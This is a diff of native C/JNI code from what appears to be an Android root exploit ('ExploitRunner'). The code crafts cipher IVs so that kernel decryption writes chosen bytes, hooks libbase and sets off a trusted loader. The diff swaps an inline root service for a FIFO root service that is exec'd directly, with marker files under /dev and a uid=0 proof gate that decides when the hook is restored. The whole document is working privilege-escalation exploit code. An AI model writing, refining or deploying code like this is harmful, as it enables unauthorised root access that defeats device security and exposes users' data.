@@ -78,7 +78,7 @@ static int      g_icv_len;    /* auth truncation in bytes (128-bit → 16) */
 static uint32_t g_seq = 1;   /* monotonically increasing per-write */
 int             g_fast_mode;  /* boot: skip serve window + cleanup */
 volatile int    g_window_close; /* load flow bitti: pencereyi erken kapat */
-volatile int    g_stage_worker_stopped; /* Java proved SIGSTOP in /proc before restoration. */
+volatile int    g_root_service_external; /* Java proved uid=0 through the exec'd FIFO service. */
 
 /* IV = AES256_ECB_DEC(key, old_content) XOR desired
  * When kernel CBC-decrypts: plaintext = AES_DEC(key, ciphertext) XOR IV
@@ -677,18 +677,20 @@ static int preflight_hook_staging(struct Reporter *reporter) {
 }
 
 static int restore_hook(struct PatchRestore *r, struct Reporter *reporter) {
-    /* Once the accept-loop worker exists, its program counter remains inside
-     * this stage. Never start libbase restoration until Java has transferred
-     * root commands to the FIFO daemon and proved the worker is in SIGSTOP.
-     * This also covers native timeout/error cleanup racing with Java setup. */
-    if (access("/dev/dfm0", F_OK) == 0 || access("/dev/.sud", F_OK) == 0) {
-        REPORTLN("@phase native_stage_worker_guard");
+    /* The mutex covers every post-clone state, including a worker blocked
+     * before dfEX. dfEX covers a failed exec and dfm0 covers a ready script.
+     * None may be restored under until the same native process receives
+     * Java's fresh uid=0 proof through the external FIFO. Fail closed on
+     * timeout, foreground loss, script failure and partial transitions. */
+    if (access("/dev/df", F_OK) == 0 || access("/dev/dfEX", F_OK) == 0 ||
+        access("/dev/dfm0", F_OK) == 0) {
+        REPORTLN("@phase native_root_service_guard");
         __sync_synchronize();
-        if (!g_stage_worker_stopped) {
-            REPORTLN("stage worker is not confirmed stopped; keeping libbase untouched");
+        if (!g_root_service_external) {
+            REPORTLN("worker/external transition has no FIFO uid=0 proof; keeping libbase untouched");
             return -1;
         }
-        REPORTLN("@phase native_stage_worker_stopped");
+        REPORTLN("@phase native_root_service_external");
     }
     if (r->tramp_valid) {
         REPORTLN("@phase native_restore_trampoline");
@@ -785,11 +787,12 @@ Java_df_root_ExploitRunner_nativeCloseWindow(JNIEnv *env __attribute__((unused))
     __sync_synchronize();
 }
 
-/* Called only after the FIFO channel repeats uid=0 and /proc confirms that
- * the accept-loop worker is stopped. It never proves root or KernelSU. */
+/* Called only after the exec'd FIFO channel completes a fresh uid=0 check.
+ * This releases restoration of the vacated stage; it never proves KernelSU
+ * or the later df_self environment gates. */
 JNIEXPORT void JNICALL
-Java_df_root_ExploitRunner_nativeMarkStageWorkerStopped(JNIEnv *env __attribute__((unused)), jclass clz __attribute__((unused))) {
-    g_stage_worker_stopped = 1;
+Java_df_root_ExploitRunner_nativeMarkRootServiceExternal(JNIEnv *env __attribute__((unused)), jclass clz __attribute__((unused))) {
+    g_root_service_external = 1;
     __sync_synchronize();
 }
 
@@ -804,7 +807,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                                                jboolean fastMode) {
     struct Reporter ro = {.env = env, .obj = reporter_obj}, *reporter = &ro;
 
-    g_stage_worker_stopped = 0;
+    g_root_service_external = 0;
     __sync_synchronize();
     g_encap_port  = (int)encapPort;
     g_sender_port = (int)senderPort;
@@ -902,19 +905,20 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     int early_socket_fail = has_marker("/dev/dfSK");
     int early_bind_fail = has_marker("/dev/dfBT");
     int early_listen_fail = has_marker("/dev/dfLI");
+    int early_external_exec = has_marker("/dev/dfEX");
     int early_daemon = has_marker("/dev/dfm0");
     int early_rooted = has_marker("/dev/dfROOTED");
-    REPORTLN("pre-arm markers: p0=%d df=%d hook=%d c1=%d c2=%d g0=%d x0=%d e1=%d r0=%d r1=%d wb=%d sk=%d bt=%d li=%d daemon=%d rooted=%d",
+    REPORTLN("pre-arm markers: p0=%d df=%d hook=%d c1=%d c2=%d g0=%d x0=%d e1=%d r0=%d r1=%d wb=%d sk=%d bt=%d li=%d ex=%d daemon=%d rooted=%d",
              early_payload, early_df, early_hook, early_clone_fail,
              early_grandclone_fail, early_grandchild, early_exec,
              early_exec_fail, early_r0, early_r1, early_wb,
              early_socket_fail, early_bind_fail, early_listen_fail,
-             early_daemon, early_rooted);
+             early_external_exec, early_daemon, early_rooted);
     if (early_payload || early_df || early_hook || early_clone_fail
             || early_grandclone_fail || early_grandchild || early_exec
             || early_exec_fail || early_r0 || early_r1 || early_wb
             || early_socket_fail || early_bind_fail || early_listen_fail
-            || early_daemon || early_rooted) {
+            || early_external_exec || early_daemon || early_rooted) {
         REPORTLN("***ABORT***: exploit markers appeared before hook arming");
         rc = 3;
         goto done;
@@ -934,7 +938,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     }
     /* Log before the checkpoint: reporting that exact phase releases the
      * Java property traffic and may fire the armed hook immediately. */
-    REPORTLN("* triggering trusted df_self + inline root service; no sud exec...");
+    REPORTLN("* triggering trusted df_self + direct-exec FIFO root service...");
     REPORTLN("@phase native_dfself_broker_trigger");
     trigger_time = time(NULL);
     trigger_attempted = 1;
@@ -951,7 +955,8 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     } markers[] = {
         /* Only markers emitted by the compact stage are polled. Later-stage
          * evidence comes first so a panic cannot regress the saved phase. */
-        { "/dev/dfm0", "inline root service listening; id still unproven", "native_daemon_ready", 2 },
+        { "/dev/dfm0", "external FIFO root service ready; id still unproven", "native_daemon_ready", 3 },
+        { "/dev/dfEX", "worker entered direct exec; external uid still unproven", "native_worker_exec", 2 },
         { "/dev/df", "libbase uid/tid gate passed; mutex acquired", "native_hook_mutex", 1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
@@ -975,7 +980,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         }
         if (saw_dfm0) {
             rc = 0;
-            REPORTLN("***INLINE ROOT SERVICE*** (dfm0; exact id uid=0 still required)");
+            REPORTLN("***EXTERNAL FIFO ROOT SERVICE*** (dfm0; exact id uid=0 still required)");
             if (!g_fast_mode) {
                 int sec;
                 for (sec = 0; sec < 300 && !g_window_close; sec++) {
@@ -1002,7 +1007,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 done:
     if (rc != 0 && trigger_attempted) report_insmod_error(reporter, trigger_time);
     REPORTLN("@phase native_cleanup");
-    if (rc == 3) REPORTLN("***FAILED***: patch, trusted loader, or inline service failed");
+    if (rc == 3) REPORTLN("***FAILED***: patch, trusted loader, or external FIFO service failed");
     REPORTLN("=== cleanup ===");
     int cleanup_rc = restore_hook(&libbase_hzh4_r, reporter);
     if (cleanup_rc == 0) {
